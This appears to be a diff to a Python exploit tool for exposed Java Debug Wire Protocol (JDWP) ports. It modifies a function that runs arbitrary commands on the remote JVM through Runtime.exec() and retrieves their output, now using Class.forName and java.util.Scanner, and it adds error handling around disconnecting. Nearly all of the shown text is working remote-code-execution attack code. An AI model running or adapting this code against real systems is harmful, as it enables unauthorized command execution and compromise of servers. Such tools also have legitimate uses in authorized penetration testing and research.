@@ -599,33 +599,25 @@ def runtime_exec_2(jdwp, cmd):
         retId = invoke_object(jdwp, thread_id, runtime_class_id, runtime_object_id, exec_method_id, string_id)
         print ("[+] Runtime.exec() successful, retId: {:#x} ".format(retId))
 
-        process_class_id = get_class_id(jdwp, "Ljava/lang/Process;")
+        class_class_id = get_class_id(jdwp, "Ljava/lang/Class;")
+        forName_method_id = get_method_id(jdwp, class_class_id, "forName", "(Ljava/lang/String;)Ljava/lang/Class;")
+
+        process_class_id = invoke_static_class(jdwp, thread_id, class_class_id, forName_method_id, get_string_id(jdwp, "java.lang.Process"))
         process_getInputStream_method_id = get_method_id(jdwp, process_class_id, "getInputStream", "()Ljava/io/InputStream;")
         inputStream_object_id = invoke_object(jdwp, thread_id, process_class_id, retId, process_getInputStream_method_id, None)
 
-        reader_class_id = get_class_id(jdwp, "Ljava/io/BufferedReader;")
-        input_stream_reader_class_id = get_class_id(jdwp, "Ljava/io/InputStreamReader;")
-        
-        isr_init_method_id = get_method_id(jdwp, input_stream_reader_class_id, "<init>", "(Ljava/io/InputStream;)V")
-        isr_object_id = new_instance(jdwp, thread_id, input_stream_reader_class_id, isr_init_method_id, inputStream_object_id)
-        
-        reader_init_method_id = get_method_id(jdwp, reader_class_id, "<init>", "(Ljava/io/Reader;)V")
-        reader_object_id = new_instance(jdwp, thread_id, reader_class_id, reader_init_method_id, isr_object_id)
+        scanner_class_id = invoke_static_class(jdwp, thread_id, class_class_id, forName_method_id, get_string_id(jdwp, "java.util.Scanner"))
+        scanner_init_method_id = get_method_id(jdwp, scanner_class_id, "<init>", "(Ljava/io/InputStream;)V")
+        scanner_object_id = new_instance(jdwp, thread_id, scanner_class_id, scanner_init_method_id, inputStream_object_id )
 
-        readLine_method_id = get_method_id(jdwp, reader_class_id, "readLine", "()Ljava/lang/String;")
-        
-        result = []
-        while True:
-            try:
-                line_string = invoke_string(jdwp, thread_id, reader_class_id, reader_object_id, readLine_method_id, None)
-                if line_string == 0:  # EOF
-                    break
-                line = jdwp.solve_string(jdwp.format(jdwp.objectIDSize, line_string))
-                result.append(line)
-            except:
-                break
+        scanner_useDelimiter_method_id = get_method_id(jdwp, scanner_class_id, "useDelimiter", "(Ljava/lang/String;)Ljava/util/Scanner;")
+        scanner_object_id_2 = invoke_object(jdwp, thread_id, scanner_class_id, scanner_object_id, scanner_useDelimiter_method_id, get_string_id(jdwp,"\\z"))
 
-        return '\n'.join(result)
+        scanner_next_method_id = get_method_id(jdwp, scanner_class_id, "next", "()Ljava/lang/String;")
+        result_string = invoke_string(jdwp, thread_id, scanner_class_id, scanner_object_id_2, scanner_next_method_id, None)
+        res = jdwp.solve_string(jdwp.format(jdwp.objectIDSize, result_string))
+
+        return res
     except Exception as e:
         print(str(e))
         jdwp.resumevm()
@@ -705,7 +697,10 @@ if __name__ == "__main__":
         client.start()
     except Exception as e:
         print("[!] Handshake failed: {}".format(str(e)))
-        client.leave()
+        try:
+            client.leave()
+        except Exception as e:
+            pass
         exit(1)
     print("[+] Dump vm description \n{}\n".format(client.description))
 
